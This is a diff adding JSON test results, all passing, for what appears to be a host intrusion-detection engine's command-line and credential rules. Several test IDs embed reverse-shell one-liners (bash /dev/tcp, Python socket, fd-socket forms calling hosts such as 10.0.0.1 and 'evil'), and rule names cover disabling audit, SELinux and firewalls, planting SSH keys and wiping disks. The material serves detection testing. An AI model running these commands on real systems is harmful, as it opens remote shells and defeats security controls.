+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv14]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv15]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv16]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv17]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv18]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv19]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv20]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv21]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv22]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv23]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv24]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv25]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv26]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv27]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv28]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[BASH_SOCKET_SHELL_V1-argv0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[NETCAT_EXEC_SHELL_V1-argv1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[PYTHON_SOCKET_SHELL_V1-argv2]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[DECODE_PIPE_SHELL_V1-argv3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[SHELL_HISTORY_DISABLE_V1-argv4]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[SHELL_HISTORY_DISABLE_V1-argv5]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[AUDIT_DISABLE_V1-argv6]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[SETUID_SHELL_V1-argv7]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[RAW_DEVICE_OVERWRITE_V1-argv8]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_supported_equivalent_command_forms[RECURSIVE_ROOT_DELETE_V1-argv9]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_language_rule_does_not_invent_other_language_evidence[PERL_SOCKET_SHELL_V1-argv0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_language_rule_does_not_invent_other_language_evidence[PHP_SOCKET_SHELL_V1-argv1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_language_rule_does_not_invent_other_language_evidence[RUBY_SOCKET_SHELL_V1-argv2]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_safe_loopback_fixture_syntax_is_recognized_from_observed_commands",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_shell_symlink_dispatch_uses_actual_shell_executable_family",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_python_requires_actual_shell_dispatch_and_valid_socket_fd_wiring[import socket,os,subprocess;s=socket.socket();s.connect((\"127.0.0.1\",4444));os.dup2(s,0);os.dup2(s,1);os.dup2(s,2);subprocess.call([\"/bin/sh\",\"-i\"])]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_python_requires_actual_shell_dispatch_and_valid_socket_fd_wiring[import socket,os,subprocess;s=socket.socket();s.connect((\"127.0.0.1\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"],executable=\"/bin/echo\")]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_python_requires_actual_shell_dispatch_and_valid_socket_fd_wiring[import socket,os,subprocess;s=socket.socket();s.connect((\"127.0.0.1\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"],stdin=subprocess.PIPE,stdout=subprocess.PIPE)]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_python_requires_actual_shell_dispatch_and_valid_socket_fd_wiring[import socket,os,subprocess;s=socket.socket();s.connect((\"127.0.0.1\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-c\",\"echo safe\"])]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_bounds_and_literal_provenance_are_required_even_for_positive_predicates[argv0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_bounds_and_literal_provenance_are_required_even_for_positive_predicates[argv1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_bounds_and_literal_provenance_are_required_even_for_positive_predicates[argv2]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i 2> /dev/tcp/127.0.0.1/4444 0<&1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i > /dev/tcp/127.0.0.1/4444 0<&1 > /dev/null]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i > /dev/tcp/127.0.0.1/4444 0<&1 1>/dev/null]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i > /dev/tcp/127.0.0.1/4444 0<&1 0</dev/null]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i 0<&1 > /dev/tcp/127.0.0.1/4444]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i 2 > /dev/tcp/127.0.0.1/4444 0<&1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i '1'> /dev/tcp/127.0.0.1/4444 0<&1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i \\\\1> /dev/tcp/127.0.0.1/4444 0<&1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[bs=0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[bs=-1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[bs=garbage]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[ibs=0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[obs=0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[cbs=-5]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[count=-1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[seek=-1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[skip=-1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[nonsense=1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[status=invalid]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[iflag=invalid]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_rejects_obviously_invalid_dd_operands[conv=invalid]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_accepts_explicit_and_restored_bidirectional_socket_mapping[bash -i 1> /dev/tcp/127.0.0.1/4444 0<&1 2>&1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_accepts_explicit_and_restored_bidirectional_socket_mapping[bash -i 0<> /dev/tcp/127.0.0.1/4444 1>&0 2>&1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_socket_shell_accepts_explicit_and_restored_bidirectional_socket_mapping[bash -i > /dev/tcp/127.0.0.1/4444 0<&1 1>/dev/null 1>&0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_raw_overwrite_still_accepts_supported_valid_dd_operands",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_selinux_disable[argv0-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_selinux_disable[argv1-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_selinux_disable[argv2-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_selinux_disable[argv3-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_selinux_disable[argv4-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_selinux_disable[argv5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_selinux_disable[argv6-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv0-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv1-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv2-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv3-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv4-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv6-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv7-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_firewall_disable[argv8-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_immutable_set[argv0-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_immutable_set[argv1-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_immutable_set[argv2-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_immutable_set[argv3-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_immutable_set[argv4-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_immutable_set[argv5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_immutable_set[argv6-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_authorized_key_write[argv0-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_authorized_key_write[argv1-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_authorized_key_write[argv2-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_authorized_key_write[argv3-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_authorized_key_write[argv4-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_authorized_key_write[argv5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_authorized_key_write[argv6-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_socat_shell[argv0-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_socat_shell[argv1-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_socat_shell[argv2-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_socat_shell[argv3-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_socat_shell[argv4-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_socat_shell[argv5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_socat_shell[argv6-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_socat_shell[argv7-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_root_user_add[argv0-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_root_user_add[argv1-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_root_user_add[argv2-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_root_user_add[argv3-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_root_user_add[argv4-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_root_user_add[argv5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_root_user_add[argv6-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_fd_socket_reverse_shell[exec 5<>/dev/tcp/10.0.0.1/4444; bash -i >&5 <&5-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_fd_socket_reverse_shell[exec 3<>/dev/tcp/evil/443; sh -i 0<&3 1>&3 2>&3-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_fd_socket_reverse_shell[exec 9<>/dev/tcp/host/9001; /bin/bash -i >&9 0<&9-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_fd_socket_reverse_shell[exec 5<>/dev/tcp/host/80; curl -s <&5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_fd_socket_reverse_shell[exec 5< /tmp/f; bash -i >&5 <&5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_fd_socket_reverse_shell[exec 5<>/dev/tcp/h/1; bash -i >&5-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv0-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv1-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv2-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv3-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv4-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv5-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv6-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv7-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv8-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv9-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv10-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv11-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line_families.py::test_security_tool_tamper[argv12-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_effective_uid_zero_transition_matches_exact_source_event",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_legitimate_transition_remains_low",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_nonmatches_do_not_invent_privilege_escalation[namespace]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_nonmatches_do_not_invent_privilege_escalation[namespace_inode]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_nonmatches_do_not_invent_privilege_escalation[drop]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_nonmatches_do_not_invent_privilege_escalation[ruid_only]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_nonmatches_do_not_invent_privilege_escalation[wrong_source]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_nonmatches_do_not_invent_privilege_escalation[wrong_type]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[tid-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[tid-0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[kernel_entry_time_ns--1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[process_start_time_ns-9223372036854775808]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[subject_scope-process]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[capture_method-polling]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[before-value6]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[after-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[boot_id-invalid]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_malformed_direct_model_fails_closed[observed_fields_version-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_wire_contract_preserves_exact_credential_data_and_rejects_unknown_fields",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_credential_coverage_gap_never_claims_polling_recovery[realtime_credentials-unavailable-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_credential_coverage_gap_never_claims_polling_recovery[realtime_credentials-realtime-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_credential_coverage_gap_never_claims_polling_recovery[realtime_credentials-polling-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_credentials.py::test_credential_coverage_gap_never_claims_polling_recovery[realtime_process-realtime-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_engine.py::test_registry_indexes_rules_and_rejects_duplicate_ids",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
